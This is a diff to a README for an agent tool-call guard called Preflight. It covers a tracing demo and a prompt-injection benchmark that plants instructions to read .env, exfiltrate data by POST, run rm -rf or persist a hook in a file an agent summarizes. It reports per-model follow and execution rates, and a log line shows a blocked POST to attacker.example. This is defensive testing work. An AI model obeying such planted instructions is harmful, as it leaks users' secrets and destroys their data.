@@ -19,16 +19,18 @@ BLOCKED http {"url": "https://attacker.example/collect", "method": "POST", ...}
 `demo/agent_sentry.py` runs the same demo with Sentry Agent Tracing: one `invoke_agent` span per run, `gen_ai.chat` spans with token counts, and `gen_ai.execute_tool` spans. Blocked calls are marked `error.type=PreflightBlocked` with the rule that fired. `PREFLIGHT_PATH` points it at an older guard for before/after runs, and `INJECT_CMD` changes the injected command.
 
 
-## Live injection result (qwen3:8b, local)
+## Live injection result (4 local models)
 
-`bench/injection_matrix.py`: 5 prompt injections (read `.env`, glob `.en?`, exfil POST, `rm -rf`, persist a hook) × 3 wordings, planted in a file the agent is asked to summarize.
+`bench/injection_matrix.py`: 5 prompt injections (read `.env`, glob `.en?`, exfil POST, `rm -rf`, persist a hook) × 3 wordings, planted in a file the agent is asked to summarize. Same agent, same tools, with and without Preflight.
 
-| | injection followed | harmful call executed |
-|---|---|---|
-| no guard | 11 / 15 | **11 / 15** |
-| Preflight | 11 / 15 | **0 / 15** |
+| model | injection followed | executed, no guard | executed, Preflight |
+|:--|:--|:--|:--|
+| gemma3:4b | 3/15 | 3/15 | **0/15** |
+| llama3.2:3b | 4/15 | 4/15 | **0/15** |
+| qwen2.5-coder:7b | 14/15 | 14/15 | **0/15** |
+| qwen3:8b | 11/15 | 11/15 | **0/15** |
 
-The model followed the injection 11 times. With Preflight in front of the tools, none of those calls ran. Raw rows: `bench/results-qwen3-8b.json`.
+Every model followed some injections. With Preflight in front of the tools, none of those calls ran. Raw rows: `bench/results-qwen3-8b.json`, `bench/results-local-3models.json`.
 
 ## Have your agent tested
 
